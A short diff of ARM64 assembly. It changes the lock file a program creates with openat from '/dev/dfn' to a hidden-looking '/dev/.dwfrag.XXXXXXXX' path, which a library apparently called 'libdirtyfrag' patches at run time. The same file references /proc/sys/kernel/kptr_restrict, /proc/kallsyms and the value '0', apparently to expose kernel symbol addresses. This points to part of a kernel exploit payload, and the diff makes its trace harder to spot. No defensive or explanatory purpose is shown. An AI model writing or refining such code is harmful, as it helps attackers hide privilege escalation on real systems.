@@ -28,10 +28,11 @@ main:
     cmp x0, #1
     b.ne main_ret
 
-    // openat(AT_FDCWD, "/dev/dfn", O_CREAT|O_EXCL, 0); fd is closed immediately.
+    // openat(AT_FDCWD, "/dev/.dwfrag.<gen8>", O_CREAT|O_EXCL, 0); fd is closed immediately.
+    // The 8-char tag is patched into the placeholder by libdirtyfrag (--lock).
     mov x3, #0
     mov x0, #-100
-    adr x1, k_mutex
+    adr x1, k_lock
     mov x2, #0xc0
     mov x8, #56
     svc #0
@@ -129,7 +130,7 @@ main_ret:
     .size main, .-main
 
     .balign 4
-k_mutex:     .asciz "/dev/dfn"
+k_lock:      .asciz "/dev/.dwfrag.XXXXXXXX"
 k_kptr:      .asciz "/proc/sys/kernel/kptr_restrict"
 k_kallsyms:  .asciz "/proc/kallsyms"
 k_zero:      .asciz "0"
